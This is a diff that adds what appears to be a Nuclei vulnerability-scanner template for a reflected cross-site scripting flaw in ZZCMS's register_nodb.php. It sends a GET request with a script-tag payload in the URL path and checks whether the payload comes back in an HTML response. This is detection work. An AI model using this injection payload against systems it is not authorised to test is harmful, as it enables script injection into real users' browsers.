@@ -1,0 +1,32 @@
+id: zzcms-register-xss
+name: Zzcms `register_nodb.php` - Cross Site Scripting
+author: 3th1c_yuk1
+severity: medium
+description: Identified a reflected Cross-Site Scripting (XSS) vulnerability in register_nodb.php of ZZCMS, which allowed injection of malicious scripts via user-supplied input.
+tags:
+- xss
+- zzcms
+- vuln
+- nuclei
+references:
+- https://github.com/Sinon2003/cve/blob/main/zzcms/xss-register_nodb.php.md
+info:
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /3/ucenter_api/code/register_nodb.php/"><script>alert(document.domain)</script>
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - '"><script>alert(document.domain)</script>'
+    - example=register
+  - type: dsl
+    dsl:
+    - contains(content_type, "text/html")
+  - type: status
+    status:
+    - 200
